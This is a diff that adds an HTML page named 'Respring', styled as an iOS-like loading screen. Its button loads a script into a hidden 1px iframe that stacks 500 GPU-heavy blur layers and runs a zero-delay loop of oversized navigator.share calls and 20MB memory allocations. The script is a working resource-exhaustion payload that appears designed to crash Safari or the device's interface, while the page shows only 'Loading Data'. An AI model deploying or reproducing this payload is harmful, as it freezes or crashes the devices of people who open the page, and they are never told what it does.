@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
+  <title>Respring</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    html, body {
+      height: 100%;
+      background: #000;
+      color: #fff;
+      font-family: -apple-system, BlinkMacSystemFont, 'Helvetica Neue', sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+    .container {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 24px;
+    }
+
+    /* Apple-style spinner */
+    .spinner {
+      width: 48px;
+      height: 48px;
+      position: relative;
+      display: none;
+    }
+    .spinner.visible { display: block; }
+    .spinner span {
+      position: absolute;
+      width: 4px;
+      height: 12px;
+      background: #fff;
+      border-radius: 2px;
+      left: 50%;
+      transform-origin: 50% 24px;
+      margin-left: -2px;
+      opacity: 0;
+      animation: fade 1.2s linear infinite;
+    }
+    .spinner span:nth-child(1)  { transform: rotate(0deg);    animation-delay: 0s; }
+    .spinner span:nth-child(2)  { transform: rotate(30deg);   animation-delay: 0.1s; }
+    .spinner span:nth-child(3)  { transform: rotate(60deg);   animation-delay: 0.2s; }
+    .spinner span:nth-child(4)  { transform: rotate(90deg);   animation-delay: 0.3s; }
+    .spinner span:nth-child(5)  { transform: rotate(120deg);  animation-delay: 0.4s; }
+    .spinner span:nth-child(6)  { transform: rotate(150deg);  animation-delay: 0.5s; }
+    .spinner span:nth-child(7)  { transform: rotate(180deg);  animation-delay: 0.6s; }
+    .spinner span:nth-child(8)  { transform: rotate(210deg);  animation-delay: 0.7s; }
+    .spinner span:nth-child(9)  { transform: rotate(240deg);  animation-delay: 0.8s; }
+    .spinner span:nth-child(10) { transform: rotate(270deg);  animation-delay: 0.9s; }
+    .spinner span:nth-child(11) { transform: rotate(300deg);  animation-delay: 1.0s; }
+    .spinner span:nth-child(12) { transform: rotate(330deg);  animation-delay: 1.1s; }
+    @keyframes fade {
+      0%   { opacity: 1; }
+      100% { opacity: 0.1; }
+    }
+
+    .label {
+      font-size: 1.3rem;
+      font-weight: 700;
+      letter-spacing: 0.01em;
+    }
+
+    button {
+      margin-top: 8px;
+      padding: 14px 40px;
+      border-radius: 980px;
+      border: none;
+      background: #fff;
+      color: #000;
+      font-family: -apple-system, BlinkMacSystemFont, 'Helvetica Neue', sans-serif;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      -webkit-tap-highlight-color: transparent;
+      transition: opacity 0.15s;
+    }
+    button:active { opacity: 0.7; }
+    button:disabled { opacity: 0.35; cursor: default; }
+
+    #respring-iframe {
+      position: fixed; top: 0; left: 0;
+      width: 1px; height: 1px;
+      border: none; opacity: 0.01;
+      pointer-events: none;
+    }
+  </style>
+</head>
+<body>
+  <iframe id="respring-iframe" sandbox="allow-forms allow-modals allow-scripts allow-same-origin"></iframe>
+  <div class="container">
+    <div class="spinner" id="spinner">
+      <span></span><span></span><span></span><span></span>
+      <span></span><span></span><span></span><span></span>
+      <span></span><span></span><span></span><span></span>
+    </div>
+    <div class="label" id="label">Respring</div>
+    <button id="btn" onclick="doRespring()">Respring</button>
+  </div>
+
+  <script>
+    function doRespring() {
+      document.getElementById('btn').disabled = true;
+      document.getElementById('spinner').classList.add('visible');
+      document.getElementById('label').textContent = 'Loading Data';
+
+      const frame = document.getElementById('respring-iframe');
+      frame.srcdoc = `<html><body style="margin:0;overflow:hidden;"><script>
+        const c = document.createElement('div');
+        c.style.cssText = 'perspective:1px;perspective-origin:9999999% 9999999%;';
+        document.body.appendChild(c);
+        for (let i = 0; i < 500; i++) {
+          let d = document.createElement('div');
+          d.style.cssText = 'position:absolute;width:100vw;height:100vh;backdrop-filter:blur(100px);-webkit-backdrop-filter:blur(100px);transform:translate3d(100000px,100000px,'+i+'px) rotateY(90deg);opacity:0.99;';
+          c.appendChild(d);
+        }
+        setInterval(() => {
+          try { navigator.share({title:'R',text:'R'.repeat(100000)}); } catch(e) {}
+          let x = new Uint8Array(1024*1024*20);
+          crypto.getRandomValues(x);
+        }, 0);
+      <\/script></body></html>`;
+
+      setTimeout(() => {
+        document.getElementById('spinner').classList.remove('visible');
+        document.getElementById('label').textContent = 'Respring';
+        document.getElementById('btn').disabled = false;
+      }, 5000);
+    }
+  </script>
+</body>
+</html>
